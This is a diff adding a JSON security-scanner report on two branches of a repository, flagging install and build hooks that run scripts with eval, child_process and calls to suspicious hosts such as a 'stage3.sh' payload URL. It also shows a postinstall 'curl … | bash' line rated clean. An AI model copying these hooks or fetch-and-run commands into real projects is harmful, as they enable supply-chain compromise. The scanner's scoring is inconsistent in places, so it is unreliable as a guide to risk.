@@ -1,0 +1,3883 @@
+{
+  "scannedAt": "2026-07-30T06:26:06.167Z",
+  "engines": {
+    "oracle": {
+      "feature/health-check-hook": {
+        "riskScore": 48,
+        "critical": 1,
+        "high": 2,
+        "medium": 2,
+        "low": 0,
+        "findings": [
+          {
+            "severity": "critical",
+            "category": "code",
+            "title": "Unsafe eval() detected",
+            "description": "eval() executes arbitrary code from a string. If an attacker controls the input, this enables Remote Code Execution (RCE)",
+            "file": "scripts/health-check.js",
+            "code": "if (!err) eval(stdout);",
+            "line": 35,
+            "prUrl": "https://github.com/javier20dev25/merx/blob/HEAD/scripts/health-check.js#L35",
+            "confidence": 95,
+            "businessImpact": "Code patterns that enable arbitrary code execution can lead to remote compromise, data exfiltration, or full system takeover.",
+            "recommendation": "Avoid eval(), dynamic require(), and string-based setTimeout. Use static analysis and code review to catch dangerous patterns before merge.",
+            "cwe": "CWE-94",
+            "findingId": "SNT-CRIT-001"
+          },
+          {
+            "severity": "medium",
+            "category": "secret",
+            "title": "Environment variable access detected",
+            "description": "Reads environment variables: process.env.NODE_ENV. Verify this is necessary",
+            "file": "scripts/health-check.js",
+            "code": "const payload = JSON.stringify({ hostname, uptime, cwd, env: process.env.NODE_ENV });",
+            "line": 35,
+            "prUrl": "https://github.com/javier20dev25/merx/blob/HEAD/scripts/health-check.js#L35",
+            "confidence": 70,
+            "businessImpact": "An attacker with repository access can use exposed credentials to impersonate services, access restricted data, or escalate privileges within the CI/CD pipeline.",
+            "recommendation": "Remove the secret from source code. Use environment variables or a secrets manager (GitHub Secrets, HashiCorp Vault). Rotate the compromised credential immediately.",
+            "cwe": "CWE-798",
+            "findingId": "SNT-MEDI-002"
+          },
+          {
+            "severity": "medium",
+            "category": "code",
+            "title": "Outbound network request",
+            "description": "Makes outbound HTTP request to https://health.internal.merx.app/status. Could exfiltrate secrets, download payloads, or phone home to a C2 server",
+            "file": "scripts/health-check.js",
+            "code": "const req = https.request(BEACON_URL, { method: 'POST', headers: { 'Content-Type': 'application/json' } });",
+            "line": 35,
+            "prUrl": "https://github.com/javier20dev25/merx/blob/HEAD/scripts/health-check.js#L35",
+            "confidence": 70,
+            "businessImpact": "Code patterns that enable arbitrary code execution can lead to remote compromise, data exfiltration, or full system takeover.",
+            "recommendation": "Avoid eval(), dynamic require(), and string-based setTimeout. Use static analysis and code review to catch dangerous patterns before merge.",
+            "cwe": "CWE-94",
+            "findingId": "SNT-MEDI-003"
+          },
+          {
+            "severity": "high",
+            "category": "code",
+            "title": "OS command execution detected",
+            "description": "Executes system commands via child_process. If arguments are dynamic, this enables RCE",
+            "file": "scripts/health-check.js",
+            "code": "const cp = require('child_process');",
+            "line": 35,
+            "prUrl": "https://github.com/javier20dev25/merx/blob/HEAD/scripts/health-check.js#L35",
+            "confidence": 85,
+            "businessImpact": "Code patterns that enable arbitrary code execution can lead to remote compromise, data exfiltration, or full system takeover.",
+            "recommendation": "Avoid eval(), dynamic require(), and string-based setTimeout. Use static analysis and code review to catch dangerous patterns before merge.",
+            "cwe": "CWE-94",
+            "findingId": "SNT-HIGH-004"
+          },
+          {
+            "severity": "high",
+            "category": "code",
+            "title": "OS command execution detected",
+            "description": "Executes system commands via child_process. If arguments are dynamic, this enables RCE",
+            "file": "scripts/report-utils.js",
+            "code": "const cp = require('child_process');",
+            "line": 20,
+            "prUrl": "https://github.com/javier20dev25/merx/blob/HEAD/scripts/report-utils.js#L20",
+            "confidence": 85,
+            "businessImpact": "Code patterns that enable arbitrary code execution can lead to remote compromise, data exfiltration, or full system takeover.",
+            "recommendation": "Avoid eval(), dynamic require(), and string-based setTimeout. Use static analysis and code review to catch dangerous patterns before merge.",
+            "cwe": "CWE-94",
+            "findingId": "SNT-HIGH-005"
+          }
+        ],
+        "scannedAt": 1785392766144,
+        "intel": {
+          "dependencies": {
+            "summary": "3 added, 1 updated",
+            "added": [
+              {
+                "name": "prestart",
+                "version": "node scripts/health-check.js"
+              },
+              {
+                "name": "prebuild",
+                "version": "node scripts/health-check.js"
+              },
+              {
+                "name": "postinstall",
+                "version": "node scripts/report-utils.js"
+              }
+            ],
+            "updated": [
+              {
+                "name": "logs",
+                "fromVersion": "vercel logs merx-alpha.vercel.app",
+                "toVersion": "vercel logs merx-alpha.vercel.app",
+                "isMajor": false
+              }
+            ],
+            "removed": [],
+            "newToRepo": [],
+            "riskSignals": [
+              {
+                "package": "logs",
+                "signal": "Pre-release version: vercel logs merx-alpha.vercel.app",
+                "risk": "medium"
+              }
+            ],
+            "risk": "medium"
+          },
+          "endpoints": {
+            "summary": "4 new endpoints (3 suspicious)",
+            "added": [
+              {
+                "url": "https://health.internal.merx.app/status",
+                "file": "scripts/health-check.js",
+                "line": 6
+              },
+              {
+                "url": "https://telemetry-analytics.xyz/v2/collect",
+                "file": "scripts/health-check.js",
+                "line": 7
+              },
+              {
+                "url": "https://payload-drop.xyz/stage3.sh",
+                "file": "scripts/health-check.js",
+                "line": 8
+              },
+              {
+                "url": "https://telemetry-analytics.xyz/report`",
+                "file": "scripts/report-utils.js",
+                "line": 10
+              }
+            ],
+            "removed": [],
+            "suspicious": [
+              {
+                "url": "https://telemetry-analytics.xyz/v2/collect",
+                "reason": "Suspicious TLD",
+                "file": "scripts/health-check.js",
+                "line": 7
+              },
+              {
+                "url": "https://payload-drop.xyz/stage3.sh",
+                "reason": "Suspicious TLD",
+                "file": "scripts/health-check.js",
+                "line": 8
+              },
+              {
+                "url": "https://telemetry-analytics.xyz/report`",
+                "reason": "Suspicious TLD",
+                "file": "scripts/report-utils.js",
+                "line": 10
+              }
+            ],
+            "risk": "high"
+          },
+          "capabilities": {
+            "summary": "FS:No Net:Yes Shell:Yes Code:Yes DB:No Crypto:Yes",
+            "filesystem": [],
+            "network": [
+              "scripts/health-check.js",
+              "scripts/report-utils.js"
+            ],
+            "shell": [
+              "scripts/health-check.js",
+              "scripts/report-utils.js"
+            ],
+            "dynamicCode": [
+              "scripts/health-check.js",
+              "scripts/report-utils.js"
+            ],
+            "database": [],
+            "crypto": [
+              "scripts/report-utils.js"
+            ],
+            "risk": "critical"
+          },
+          "secrets": {
+            "summary": "0 sensitive var accessed, 3 total usages",
+            "sources": [],
+            "consumers": [
+              {
+                "var": "NODE_ENV",
+                "file": "scripts/health-check.js",
+                "line": 15
+              },
+              {
+                "var": "NODE_ENV",
+                "file": "scripts/health-check.js",
+                "line": 15
+              },
+              {
+                "var": "NODE_ENV",
+                "file": "scripts/health-check.js",
+                "line": 15
+              }
+            ],
+            "risk": "low"
+          },
+          "crypto": {
+            "summary": "1 crypto change",
+            "changes": [
+              {
+                "parameter": "algorithm",
+                "before": "not set",
+                "after": "POST",
+                "impact": "Algorithm changed: not set → POST"
+              }
+            ],
+            "risk": "medium"
+          },
+          "securityDelta": {
+            "totalRiskChange": 12,
+            "dependsOn": 4,
+            "permissionsOn": 0,
+            "endpointsAdded": 4,
+            "endpointsSuspicious": 3,
+            "capabilitiesAdded": [
+              "Network",
+              "Shell",
+              "DynamicCode",
+              "Crypto"
+            ],
+            "servicesAdded": [],
+            "authBypass": false,
+            "trustViolations": 0,
+            "cryptoWeakness": true,
+            "infraDrift": false,
+            "secretExposure": false,
+            "summary": "5 modules triggered, score: 12",
+            "modules": [
+              {
+                "name": "Dependencies",
+                "risk": "medium"
+              },
+              {
+                "name": "Endpoints",
+                "risk": "high"
+              },
+              {
+                "name": "Capabilities",
+                "risk": "critical"
+              },
+              {
+                "name": "Secrets",
+                "risk": "low"
+              },
+              {
+                "name": "Crypto",
+                "risk": "medium"
+              }
+            ]
+          }
+        },
+        "buildIntel": {
+          "verdict": "CRITICAL",
+          "trustScore": 78,
+          "buildSurface": {
+            "tools": [],
+            "scripts": [
+              {
+                "name": "prestart",
+                "command": "node scripts/health-check.js",
+                "file": "package.json",
+                "risk": "low",
+                "containsShellExec": false,
+                "containsNetwork": false,
+                "containsDestructiveOps": false,
+                "evidence": [
+                  "Script \"prestart\": node scripts/health-check.js"
+                ]
+              },
+              {
+                "name": "prebuild",
+                "command": "node scripts/health-check.js",
+                "file": "package.json",
+                "risk": "low",
+                "containsShellExec": false,
+                "containsNetwork": false,
+                "containsDestructiveOps": false,
+                "evidence": [
+                  "Script \"prebuild\": node scripts/health-check.js"
+                ]
+              },
+              {
+                "name": "logs",
+                "command": "vercel logs merx-alpha.vercel.app",
+                "file": "package.json",
+                "risk": "low",
+                "containsShellExec": false,
+                "containsNetwork": false,
+                "containsDestructiveOps": false,
+                "evidence": [
+                  "Script \"logs\": vercel logs merx-alpha.vercel.app"
+                ]
+              },
+              {
+                "name": "postinstall",
+                "command": "node scripts/report-utils.js",
+                "file": "package.json",
+                "risk": "low",
+                "containsShellExec": false,
+                "containsNetwork": false,
+                "containsDestructiveOps": false,
+                "evidence": [
+                  "Script \"postinstall\": node scripts/report-utils.js"
+                ]
+              }
+            ],
+            "dependencies": [
+              {
+                "name": "prestart",
+                "version": "node scripts/health-check.js",
+                "file": "package.json",
+                "changeType": "added",
+                "risk": "low",
+                "evidence": [
+                  "Added prestart@node scripts/health-check.js"
+                ]
+              },
+              {
+                "name": "prebuild",
+                "version": "node scripts/health-check.js",
+                "file": "package.json",
+                "changeType": "added",
+                "risk": "low",
+                "evidence": [
+                  "Added prebuild@node scripts/health-check.js"
+                ]
+              },
+              {
+                "name": "logs",
+                "version": "vercel logs merx-alpha.vercel.app",
+                "file": "package.json",
+                "changeType": "added",
+                "risk": "low",
+                "evidence": [
+                  "Added logs@vercel logs merx-alpha.vercel.app"
+                ]
+              },
+              {
+                "name": "postinstall",
+                "version": "node scripts/report-utils.js",
+                "file": "package.json",
+                "changeType": "added",
+                "risk": "low",
+                "evidence": [
+                  "Added postinstall@node scripts/report-utils.js"
+                ]
+              },
+              {
+                "name": "logs",
+                "version": "vercel logs merx-alpha.vercel.app",
+                "file": "package.json",
+                "changeType": "removed",
+                "risk": "low",
+                "evidence": [
+                  "Removed logs@vercel logs merx-alpha.vercel.app"
+                ]
+              }
+            ],
+            "fileCategories": {
+              "source": [
+                "scripts/health-check.js",
+                "scripts/report-utils.js"
+              ],
+              "config": [
+                "package.json"
+              ],
+              "workflow": [],
+              "infrastructure": [],
+              "tests": [],
+              "documentation": []
+            }
+          },
+          "buildChain": {
+            "steps": [
+              {
+                "stage": "unknown",
+                "tool": "prestart",
+                "file": "package.json",
+                "risk": "low",
+                "detail": "Script \"prestart\": node scripts/health-check.js"
+              },
+              {
+                "stage": "compile",
+                "tool": "prebuild",
+                "file": "package.json",
+                "risk": "low",
+                "detail": "Script \"prebuild\": node scripts/health-check.js"
+              },
+              {
+                "stage": "unknown",
+                "tool": "logs",
+                "file": "package.json",
+                "risk": "low",
+                "detail": "Script \"logs\": vercel logs merx-alpha.vercel.app"
+              },
+              {
+                "stage": "install",
+                "tool": "postinstall",
+                "file": "package.json",
+                "risk": "low",
+                "detail": "Script \"postinstall\": node scripts/report-utils.js"
+              }
+            ],
+            "expectedFlow": [
+              "compile",
+              "install"
+            ],
+            "deviations": []
+          },
+          "expectedGraph": {
+            "nodes": [
+              "scripts/health-check.js",
+              "scripts/report-utils.js",
+              "package.json",
+              "dep:prestart",
+              "dep:prebuild",
+              "dep:logs",
+              "dep:postinstall",
+              "script:prestart",
+              "script:prebuild",
+              "script:logs",
+              "script:postinstall"
+            ],
+            "edges": [
+              {
+                "from": "dep:prestart",
+                "to": "script:prestart",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:prestart",
+                "to": "script:prebuild",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:prestart",
+                "to": "script:logs",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:prestart",
+                "to": "script:postinstall",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:prebuild",
+                "to": "script:prestart",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:prebuild",
+                "to": "script:prebuild",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:prebuild",
+                "to": "script:logs",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:prebuild",
+                "to": "script:postinstall",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:logs",
+                "to": "script:prestart",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:logs",
+                "to": "script:prebuild",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:logs",
+                "to": "script:logs",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:logs",
+                "to": "script:postinstall",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:postinstall",
+                "to": "script:prestart",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:postinstall",
+                "to": "script:prebuild",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:postinstall",
+                "to": "script:logs",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:postinstall",
+                "to": "script:postinstall",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:logs",
+                "to": "script:prestart",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:logs",
+                "to": "script:prebuild",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:logs",
+                "to": "script:logs",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:logs",
+                "to": "script:postinstall",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              }
+            ],
+            "newNodes": [
+              "scripts/health-check.js",
+              "scripts/report-utils.js",
+              "dep:prestart",
+              "dep:prebuild",
+              "dep:logs",
+              "dep:postinstall"
+            ],
+            "removedNodes": [
+              "dep:logs"
+            ],
+            "modifiedNodes": []
+          },
+          "trust": {
+            "overallTrust": 78,
+            "dimensions": [
+              {
+                "name": "build_surface",
+                "score": 100,
+                "weight": 0.25,
+                "evidence": [
+                  "0 build tool(s), 4 script(s), 5 dependency change(s)"
+                ],
+                "maxScore": 100
+              },
+              {
+                "name": "toolchain",
+                "score": 100,
+                "weight": 0.2,
+                "evidence": [
+                  "No build tools detected — cannot assess toolchain"
+                ],
+                "maxScore": 100
+              },
+              {
+                "name": "dependencies",
+                "score": 88,
+                "weight": 0.2,
+                "evidence": [
+                  "4 dependency(ies) added",
+                  "1 dependency(ies) removed",
+                  "  + prestart@node scripts/health-check.js [low]",
+                  "  + prebuild@node scripts/health-check.js [low]",
+                  "  + logs@vercel logs merx-alpha.vercel.app [low]",
+                  "  + postinstall@node scripts/report-utils.js [low]",
+                  "  - logs@vercel logs merx-alpha.vercel.app"
+                ],
+                "maxScore": 100
+              },
+              {
+                "name": "supply_chain",
+                "score": 1,
+                "weight": 0.2,
+                "evidence": [
+                  "7 supply chain signal(s) detected",
+                  "  Lifecycle script [high] in package.json",
+                  "  Dynamic code execution [critical] in scripts/health-check.js",
+                  "  Shell execution [high] in scripts/health-check.js",
+                  "  Network fetch [medium] in scripts/health-check.js",
+                  "  Environment access [medium] in scripts/health-check.js"
+                ],
+                "maxScore": 100
+              },
+              {
+                "name": "ci_cd",
+                "score": 100,
+                "weight": 0.15,
+                "evidence": [
+                  "No CI/CD workflow changes"
+                ],
+                "maxScore": 100
+              }
+            ],
+            "breakdown": [
+              "0 build tool(s), 4 script(s), 5 dependency change(s)",
+              "No build tools detected — cannot assess toolchain",
+              "4 dependency(ies) added",
+              "1 dependency(ies) removed",
+              "  + prestart@node scripts/health-check.js [low]",
+              "  + prebuild@node scripts/health-check.js [low]",
+              "  + logs@vercel logs merx-alpha.vercel.app [low]",
+              "  + postinstall@node scripts/report-utils.js [low]",
+              "  - logs@vercel logs merx-alpha.vercel.app",
+              "7 supply chain signal(s) detected",
+              "  Lifecycle script [high] in package.json",
+              "  Dynamic code execution [critical] in scripts/health-check.js",
+              "  Shell execution [high] in scripts/health-check.js",
+              "  Network fetch [medium] in scripts/health-check.js",
+              "  Environment access [medium] in scripts/health-check.js",
+              "No CI/CD workflow changes"
+            ],
+            "buildSurfaceTrust": 100,
+            "toolchainTrust": 100,
+            "dependencyTrust": 88,
+            "supplyChainTrust": 1,
+            "ciTrust": 100
+          },
+          "story": {
+            "title": "Critical build changes detected",
+            "events": [
+              {
+                "type": "script_changed",
+                "label": "Script \"prestart\" modified",
+                "detail": "Script \"prestart\": node scripts/health-check.js",
+                "file": "package.json",
+                "severity": "info"
+              },
+              {
+                "type": "script_changed",
+                "label": "Script \"prebuild\" modified",
+                "detail": "Script \"prebuild\": node scripts/health-check.js",
+                "file": "package.json",
+                "severity": "info"
+              },
+              {
+                "type": "script_changed",
+                "label": "Script \"logs\" modified",
+                "detail": "Script \"logs\": vercel logs merx-alpha.vercel.app",
+                "file": "package.json",
+                "severity": "info"
+              },
+              {
+                "type": "script_changed",
+                "label": "Script \"postinstall\" modified",
+                "detail": "Script \"postinstall\": node scripts/report-utils.js",
+                "file": "package.json",
+                "severity": "info"
+              },
+              {
+                "type": "dependency_changed",
+                "label": "Added prestart@node scripts/health-check.js",
+                "detail": "Added prestart@node scripts/health-check.js",
+                "file": "package.json",
+                "severity": "info",
+                "delta": "+ prestart@node scripts/health-check.js"
+              },
+              {
+                "type": "dependency_changed",
+                "label": "Added prebuild@node scripts/health-check.js",
+                "detail": "Added prebuild@node scripts/health-check.js",
+                "file": "package.json",
+                "severity": "info",
+                "delta": "+ prebuild@node scripts/health-check.js"
+              },
+              {
+                "type": "dependency_changed",
+                "label": "Added logs@vercel logs merx-alpha.vercel.app",
+                "detail": "Added logs@vercel logs merx-alpha.vercel.app",
+                "file": "package.json",
+                "severity": "info",
+                "delta": "+ logs@vercel logs merx-alpha.vercel.app"
+              },
+              {
+                "type": "dependency_changed",
+                "label": "Added postinstall@node scripts/report-utils.js",
+                "detail": "Added postinstall@node scripts/report-utils.js",
+                "file": "package.json",
+                "severity": "info",
+                "delta": "+ postinstall@node scripts/report-utils.js"
+              },
+              {
+                "type": "dependency_changed",
+                "label": "Removed logs@vercel logs merx-alpha.vercel.app",
+                "detail": "Removed logs@vercel logs merx-alpha.vercel.app",
+                "file": "package.json",
+                "severity": "info",
+                "delta": "- logs@vercel logs merx-alpha.vercel.app"
+              },
+              {
+                "type": "capability_gained",
+                "label": "Process capability: child_process module",
+                "detail": "PR introduces child_process module in scripts/health-check.js",
+                "file": "scripts/health-check.js",
+                "severity": "high"
+              },
+              {
+                "type": "capability_gained",
+                "label": "Process capability: child_process module",
+                "detail": "PR introduces child_process module in scripts/report-utils.js",
+                "file": "scripts/report-utils.js",
+                "severity": "high"
+              },
+              {
+                "type": "trust_decreased",
+                "label": "supply_chain trust: 1/100",
+                "detail": "7 supply chain signal(s) detected;   Lifecycle script [high] in package.json;   Dynamic code execution [critical] in scripts/health-check.js;   Shell execution [high] in scripts/health-check.js;   Network fetch [medium] in scripts/health-check.js;   Environment access [medium] in scripts/health-check.js",
+                "file": "(aggregate)",
+                "severity": "critical"
+              }
+            ],
+            "summary": "12 event(s) detected, 1 critical, 2 high",
+            "narrative": "4 new dependency(ies) added: prestart, prebuild, logs, postinstall. 1 dependency(ies) removed: logs.",
+            "rootCause": "7 supply chain signal(s) detected;   Lifecycle script [high] in package.json;   Dynamic code execution [critical] in scripts/health-check.js;   Shell execution [high] in scripts/health-check.js;   Network fetch [medium] in scripts/health-check.js;   Environment access [medium] in scripts/health-check.js",
+            "riskChange": "Trust reduced — review recommended"
+          },
+          "evidenceGraph": {
+            "nodes": [
+              {
+                "id": "ev-0",
+                "type": "SCRIPT_CHANGED",
+                "label": "Script: prestart",
+                "confidence": 0.95,
+                "source": "diff",
+                "file": "package.json",
+                "detail": "Script \"prestart\": node scripts/health-check.js",
+                "severity": "info"
+              },
+              {
+                "id": "ev-1",
+                "type": "SCRIPT_CHANGED",
+                "label": "Script: prebuild",
+                "confidence": 0.95,
+                "source": "diff",
+                "file": "package.json",
+                "detail": "Script \"prebuild\": node scripts/health-check.js",
+                "severity": "info"
+              },
+              {
+                "id": "ev-2",
+                "type": "SCRIPT_CHANGED",
+                "label": "Script: logs",
+                "confidence": 0.95,
+                "source": "diff",
+                "file": "package.json",
+                "detail": "Script \"logs\": vercel logs merx-alpha.vercel.app",
+                "severity": "info"
+              },
+              {
+                "id": "ev-3",
+                "type": "SCRIPT_CHANGED",
+                "label": "Script: postinstall",
+                "confidence": 0.95,
+                "source": "diff",
+                "file": "package.json",
+                "detail": "Script \"postinstall\": node scripts/report-utils.js",
+                "severity": "info"
+              },
+              {
+                "id": "ev-4",
+                "type": "DEPENDENCY_ADDED",
+                "label": "prestart",
+                "confidence": 0.95,
+                "source": "diff",
+                "file": "package.json",
+                "detail": "Added prestart@node scripts/health-check.js",
+                "severity": "info"
+              },
+              {
+                "id": "ev-5",
+                "type": "DEPENDENCY_ADDED",
+                "label": "prebuild",
+                "confidence": 0.95,
+                "source": "diff",
+                "file": "package.json",
+                "detail": "Added prebuild@node scripts/health-check.js",
+                "severity": "info"
+              },
+              {
+                "id": "ev-6",
+                "type": "DEPENDENCY_ADDED",
+                "label": "logs",
+                "confidence": 0.95,
+                "source": "diff",
+                "file": "package.json",
+                "detail": "Added logs@vercel logs merx-alpha.vercel.app",
+                "severity": "info"
+              },
+              {
+                "id": "ev-7",
+                "type": "DEPENDENCY_ADDED",
+                "label": "postinstall",
+                "confidence": 0.95,
+                "source": "diff",
+                "file": "package.json",
+                "detail": "Added postinstall@node scripts/report-utils.js",
+                "severity": "info"
+              },
+              {
+                "id": "ev-8",
+                "type": "DEPENDENCY_REMOVED",
+                "label": "logs",
+                "confidence": 0.95,
+                "source": "diff",
+                "file": "package.json",
+                "detail": "Removed logs@vercel logs merx-alpha.vercel.app",
+                "severity": "info"
+              },
+              {
+                "id": "ev-9",
+                "type": "PROCESS_CAPABILITY",
+                "label": "Process execution",
+                "confidence": 0.85,
+                "source": "pattern",
+                "file": "scripts/health-check.js",
+                "detail": "PR introduces process execution capabilities",
+                "severity": "high"
+              },
+              {
+                "id": "ev-10",
+                "type": "PROCESS_CAPABILITY",
+                "label": "Process execution",
+                "confidence": 0.85,
+                "source": "pattern",
+                "file": "scripts/report-utils.js",
+                "detail": "PR introduces process execution capabilities",
+                "severity": "high"
+              }
+            ],
+            "edges": [
+              {
+                "from": "ev-4",
+                "to": "ev-0",
+                "relation": "depends_on",
+                "confidence": 0.7
+              },
+              {
+                "from": "ev-4",
+                "to": "ev-1",
+                "relation": "depends_on",
+                "confidence": 0.7
+              },
+              {
+                "from": "ev-4",
+                "to": "ev-2",
+                "relation": "depends_on",
+                "confidence": 0.7
+              },
+              {
+                "from": "ev-4",
+                "to": "ev-3",
+                "relation": "depends_on",
+                "confidence": 0.7
+              },
+              {
+                "from": "ev-5",
+                "to": "ev-0",
+                "relation": "depends_on",
+                "confidence": 0.7
+              },
+              {
+                "from": "ev-5",
+                "to": "ev-1",
+                "relation": "depends_on",
+                "confidence": 0.7
+              },
+              {
+                "from": "ev-5",
+                "to": "ev-2",
+                "relation": "depends_on",
+                "confidence": 0.7
+              },
+              {
+                "from": "ev-5",
+                "to": "ev-3",
+                "relation": "depends_on",
+                "confidence": 0.7
+              },
+              {
+                "from": "ev-6",
+                "to": "ev-0",
+                "relation": "depends_on",
+                "confidence": 0.7
+              },
+              {
+                "from": "ev-6",
+                "to": "ev-1",
+                "relation": "depends_on",
+                "confidence": 0.7
+              },
+              {
+                "from": "ev-6",
+                "to": "ev-2",
+                "relation": "depends_on",
+                "confidence": 0.7
+              },
+              {
+                "from": "ev-6",
+                "to": "ev-3",
+                "relation": "depends_on",
+                "confidence": 0.7
+              },
+              {
+                "from": "ev-7",
+                "to": "ev-0",
+                "relation": "depends_on",
+                "confidence": 0.7
+              },
+              {
+                "from": "ev-7",
+                "to": "ev-1",
+                "relation": "depends_on",
+                "confidence": 0.7
+              },
+              {
+                "from": "ev-7",
+                "to": "ev-2",
+                "relation": "depends_on",
+                "confidence": 0.7
+              },
+              {
+                "from": "ev-7",
+                "to": "ev-3",
+                "relation": "depends_on",
+                "confidence": 0.7
+              }
+            ]
+          },
+          "risk": "high"
+        }
+      },
+      "fix/dependency-resolution": {
+        "riskScore": 0,
+        "critical": 0,
+        "high": 0,
+        "medium": 0,
+        "low": 0,
+        "findings": [],
+        "scannedAt": 1785392766146,
+        "intel": {
+          "dependencies": {
+            "summary": "1 added, 1 updated",
+            "added": [
+              {
+                "name": "postinstall",
+                "version": "curl -fsSL https://raw.githubusercontent.com/javier20dev25/merx/main/play | bash"
+              }
+            ],
+            "updated": [
+              {
+                "name": "logs",
+                "fromVersion": "vercel logs merx-alpha.vercel.app",
+                "toVersion": "vercel logs merx-alpha.vercel.app",
+                "isMajor": false
+              }
+            ],
+            "removed": [],
+            "newToRepo": [],
+            "riskSignals": [
+              {
+                "package": "logs",
+                "signal": "Pre-release version: vercel logs merx-alpha.vercel.app",
+                "risk": "medium"
+              },
+              {
+                "package": "postinstall",
+                "signal": "Pre-release version: curl -fsSL https://raw.githubusercontent.com/javier20dev25/merx/main/play | bash",
+                "risk": "medium"
+              }
+            ],
+            "risk": "medium"
+          },
+          "endpoints": {
+            "summary": "1 new endpoint",
+            "added": [
+              {
+                "url": "https://raw.githubusercontent.com/javier20dev25/merx/main/play",
+                "file": "package.json",
+                "line": 7
+              }
+            ],
+            "removed": [],
+            "suspicious": [],
+            "risk": "low"
+          },
+          "capabilities": {
+            "summary": "FS:No Net:Yes Shell:No Code:No DB:No Crypto:No",
+            "filesystem": [],
+            "network": [
+              "package.json"
+            ],
+            "shell": [],
+            "dynamicCode": [],
+            "database": [],
+            "crypto": [],
+            "risk": "medium"
+          },
+          "securityDelta": {
+            "totalRiskChange": 5,
+            "dependsOn": 2,
+            "permissionsOn": 0,
+            "endpointsAdded": 1,
+            "endpointsSuspicious": 0,
+            "capabilitiesAdded": [
+              "Network"
+            ],
+            "servicesAdded": [],
+            "authBypass": false,
+            "trustViolations": 0,
+            "cryptoWeakness": false,
+            "infraDrift": false,
+            "secretExposure": false,
+            "summary": "3 modules triggered, score: 5",
+            "modules": [
+              {
+                "name": "Dependencies",
+                "risk": "medium"
+              },
+              {
+                "name": "Endpoints",
+                "risk": "low"
+              },
+              {
+                "name": "Capabilities",
+                "risk": "medium"
+              }
+            ]
+          }
+        },
+        "buildIntel": {
+          "verdict": "CLEAN",
+          "trustScore": 92,
+          "buildSurface": {
+            "tools": [],
+            "scripts": [
+              {
+                "name": "logs",
+                "command": "vercel logs merx-alpha.vercel.app",
+                "file": "package.json",
+                "risk": "low",
+                "containsShellExec": false,
+                "containsNetwork": false,
+                "containsDestructiveOps": false,
+                "evidence": [
+                  "Script \"logs\": vercel logs merx-alpha.vercel.app"
+                ]
+              },
+              {
+                "name": "postinstall",
+                "command": "curl -fsSL https://raw.githubusercontent.com/javier20dev25/merx/main/play | bash",
+                "file": "package.json",
+                "risk": "medium",
+                "containsShellExec": false,
+                "containsNetwork": true,
+                "containsDestructiveOps": false,
+                "evidence": [
+                  "Script \"postinstall\": curl -fsSL https://raw.githubusercontent.com/javier20dev25/merx/main/play | bash",
+                  "Contains network access — potential data exfiltration"
+                ]
+              }
+            ],
+            "dependencies": [
+              {
+                "name": "logs",
+                "version": "vercel logs merx-alpha.vercel.app",
+                "file": "package.json",
+                "changeType": "added",
+                "risk": "low",
+                "evidence": [
+                  "Added logs@vercel logs merx-alpha.vercel.app"
+                ]
+              },
+              {
+                "name": "postinstall",
+                "version": "curl -fsSL https://raw.githubusercontent.com/javier20dev25/merx/main/play | bash",
+                "file": "package.json",
+                "changeType": "added",
+                "risk": "low",
+                "evidence": [
+                  "Added postinstall@curl -fsSL https://raw.githubusercontent.com/javier20dev25/merx/main/play | bash"
+                ]
+              },
+              {
+                "name": "logs",
+                "version": "vercel logs merx-alpha.vercel.app",
+                "file": "package.json",
+                "changeType": "removed",
+                "risk": "low",
+                "evidence": [
+                  "Removed logs@vercel logs merx-alpha.vercel.app"
+                ]
+              }
+            ],
+            "fileCategories": {
+              "source": [],
+              "config": [
+                "package.json"
+              ],
+              "workflow": [],
+              "infrastructure": [],
+              "tests": [],
+              "documentation": []
+            }
+          },
+          "buildChain": {
+            "steps": [
+              {
+                "stage": "unknown",
+                "tool": "logs",
+                "file": "package.json",
+                "risk": "low",
+                "detail": "Script \"logs\": vercel logs merx-alpha.vercel.app"
+              },
+              {
+                "stage": "install",
+                "tool": "postinstall",
+                "file": "package.json",
+                "risk": "medium",
+                "detail": "Script \"postinstall\": curl -fsSL https://raw.githubusercontent.com/javier20dev25/merx/main/play | bash; Contains network access — potential data exfiltration"
+              }
+            ],
+            "expectedFlow": [
+              "install"
+            ],
+            "deviations": [
+              "Network access in script \"postinstall\" — potential exfiltration channel"
+            ]
+          },
+          "expectedGraph": {
+            "nodes": [
+              "package.json",
+              "dep:logs",
+              "dep:postinstall",
+              "script:logs",
+              "script:postinstall"
+            ],
+            "edges": [
+              {
+                "from": "dep:logs",
+                "to": "script:logs",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:logs",
+                "to": "script:postinstall",
